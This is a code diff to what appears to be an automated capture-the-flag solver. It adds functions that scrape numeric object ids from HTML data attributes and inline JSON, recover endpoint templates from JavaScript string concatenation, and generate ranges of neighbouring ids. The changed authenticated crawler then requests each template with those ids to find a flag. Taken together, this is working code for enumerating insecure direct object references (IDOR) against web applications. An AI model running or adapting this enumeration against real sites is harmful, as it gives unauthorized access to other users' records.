@@ -286,6 +286,59 @@ def numeric_templates(paths):
     return sorted(out)
 
 
+DATA_ID_RE = re.compile(r'data-[\w-]*id[\w-]*\s*=\s*["\'](\d{1,12})["\']', re.I)
+JSON_ID_RE = re.compile(r'["\'][\w]*(?:^|_)?id["\']\s*:\s*(\d{1,12})', re.I)
+JS_URLCONCAT_RE = re.compile(r'''["'](/[\w./-]*?)["']\s*\+\s*[\w.$]+\s*\+\s*["'](/[\w./-]*?)["']''')
+
+
+def harvest_ids(html):
+    """Numeric ids a page exposes OUTSIDE hrefs — `data-order-id="300123"` attributes and inline-JSON
+    id fields (`"order_id": 300401`). Modern apps carry object ids in data-* attrs / JSON and build the
+    URL in JavaScript, so href-only link parsing never sees them. Pure."""
+    ids = set()
+    for m in DATA_ID_RE.finditer(html or ""):
+        ids.add(int(m.group(1)))
+    for m in JSON_ID_RE.finditer(html or ""):
+        ids.add(int(m.group(1)))
+    return ids
+
+
+def js_url_templates(html):
+    """IDOR templates from JS string-concatenation URL building, e.g. `'/order/' + orderId + '/receipt'`
+    → `/order/{id}/receipt`. These endpoints appear in no href. Pure."""
+    out = set()
+    for pre, post in JS_URLCONCAT_RE.findall(html or ""):
+        t = ("/" + pre.strip("/") + "/{id}/" + post.strip("/")).replace("//", "/").rstrip("/")
+        if "{id}" in t:
+            out.add(t)
+    return out
+
+
+def idor_candidates(observed, span_cap=500, window=24, limit=1400):
+    """IDOR id candidates to fuzz: the small 0..24 range, the OBSERVED ids, their close neighbors, and
+    the bounded RANGE the observed ids span (the "fuzz with similar values" pattern — a flag object
+    usually sits among the ids a logged-in user can already see). Bounded to `limit` total. Pure."""
+    cand = list(range(0, 25))
+    obs = sorted(set(int(i) for i in observed if int(i) >= 0))
+    if obs:
+        lo, hi = obs[0], obs[-1]
+        for v in obs:
+            cand += [v - 2, v - 1, v, v + 1, v + 2]
+        if hi - lo <= span_cap:
+            cand += list(range(lo, hi + 1))
+        else:
+            for v in obs:                      # span too wide — fuzz a window around each observed id
+                cand += list(range(v - window, v + window + 1))
+    out, seen = [], set()
+    for i in cand:
+        if i >= 0 and i not in seen:
+            seen.add(i)
+            out.append(i)
+            if len(out) >= limit:
+                break
+    return out
+
+
 def name_hints(cid):
     """Lowercased alnum tokens of a challenge id — weak-secret candidates ('the app name')."""
     return [t.lower() for t in re.split(r"[^A-Za-z0-9]+", cid or "") if t]
@@ -331,7 +384,7 @@ def _browse_authed(fetch, base, flag, cookie, token, idpaths, note):
     g = lambda p: _get(fetch, base + p, cookie=cookie, token=token)
     frontier = list(dict.fromkeys(LANDING_PATHS + [p for p in idpaths if "{" not in p]))
     seen = set(frontier)
-    links = set()
+    links, obs_ids, js_tmpls = set(), set(), set()
     for _hop in range(2):
         nxt = []
         for p in frontier[:40]:
@@ -339,6 +392,8 @@ def _browse_authed(fetch, base, flag, cookie, token, idpaths, note):
             c = _cap(body, flag, f"authed:{note}:{p}")
             if c[0]:
                 return c
+            obs_ids |= harvest_ids(body or "")          # data-*-id attrs + inline-JSON ids
+            js_tmpls |= js_url_templates(body or "")    # JS-concatenated IDOR URLs (no href)
             for l in parse_links(body or ""):
                 links.add(l)
                 if l not in seen and re.search(
@@ -349,10 +404,11 @@ def _browse_authed(fetch, base, flag, cookie, token, idpaths, note):
         frontier = nxt
         if not frontier:
             break
-    templates = set(p for p in idpaths if "{" in p) | set(numeric_templates(links | seen))
+    templates = set(p for p in idpaths if "{" in p) | set(numeric_templates(links | seen)) | js_tmpls
+    cand = idor_candidates(obs_ids)                      # observed-id range + neighbors, not blind 0..25
     for p in sorted(templates):
         tmpl = re.sub(r"\{[^}]+\}", "{}", p)
-        for i in range(0, 26):
+        for i in cand:
             c = _cap(g(tmpl.format(i)), flag, f"authed-idor:{note}:{p}={i}")
             if c[0]:
                 return c
